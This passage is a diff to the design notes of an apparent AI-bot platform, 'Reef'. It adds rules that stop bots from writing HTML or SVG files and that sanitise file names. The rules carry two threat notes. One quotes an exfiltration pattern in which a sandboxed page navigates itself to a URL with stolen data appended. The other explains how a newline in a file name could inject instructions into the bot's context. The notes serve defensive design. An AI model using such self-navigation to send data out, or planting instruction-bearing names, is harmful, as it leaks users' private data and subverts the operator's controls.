@@ -1614,6 +1614,21 @@ Each result is the tool result the model got.
   chat: start a job to make it."** Why: a session is about 40k tokens and 8 KB is about 2k of them;
   charts, HTML, PDFs, spreadsheets, long reports and full rewrites are a job's work, which has the
   room. Replaces no limit.
+- **A bot may not `Write` or `Edit` an `.html`, `.htm` or `.svg` file: "Pages and drawings come from a
+  job: start a job to make it."** (art.11; owner to confirm.) Why: a page in the sealed frame can
+  send what it holds out by navigating itself (`location.href = "https://…?" + data`), which no CSP
+  stops, and a bot may hold text from outside in its session (Slack, a search, a job's report). A
+  job's session holds none of the bot's memory, Slack or email, so a page it makes has nothing of
+  Reef's to carry out. Replaces the frame "holding nothing of Reef's" because the bot wrote
+  nothing but text (below). The `<artifacts>` block already sends HTML to a job.
+- **A bot's file name is safe, or the `Write` or `Edit` is denied:** letters, digits, `-`, `_`, `.`
+  and spaces only, not starting with `.`, `:` or `-`, at most 100 bytes (art.12; the denial says the
+  rule). A job's file name is made safe the same way by `Add` (anything else becomes `-`, leading
+  `. : -` dropped, cut to 100 bytes with its extension kept, `file` for nothing left), before the
+  `-2` for a clash. Why: the name is a path, a git pathspec, a `<known>` line the bot reads and a
+  URL; a job names its files from a repo or the web, so a newline in a name would be a line of
+  instructions in `<artifacts>`. "Code makes a safe file name" (the grill) is done at these two
+  doors, so `<artifacts>` only ever holds safe names.
 - **The rule for the bot is in `<known>`, as an `<artifacts>` block,** the first after memory's: the
   folder's full path, that the four tools work in that folder only (up to 8 KB a Write or Edit) and
   are never to look for a repo, a file or data elsewhere, one sentence (hand charts, HTML, PDFs,
@@ -1724,8 +1739,10 @@ Each result is the tool result the model got.
   library only. The page is shown from text, not from the content route's address, so that the
   policy is ours; opened on its own the route is `sandbox` (above). The frame's background is white,
   since a page is drawn for paper. Known limit: a CSP can't stop a page from navigating its own frame
-  (`location = "https://…"`), which would carry out what the page itself holds; the frame holds
-  nothing of Reef's. Replaces letting the page run as Reef's origin, which any script could abuse.
+  (`location = "https://…"`), which would carry out what the page itself holds. Only a job makes a
+  page (above), and a job's session holds none of the bot's memory, Slack or email, so the page holds
+  nothing of Reef's; what a job read from a repo or the web can still be carried out by the page it
+  made. Replaces letting the page run as Reef's origin, which any script could abuse.
 - **A few chart libraries ship with Reef,** for a job to use in an HTML artifact: Chart.js, at
   `/artifact-libs/chart.umd.js` (`<script src="/artifact-libs/chart.umd.js"></script>`, then
   `new Chart(…)`). The path is the one the CSP names; any other script source is refused. The
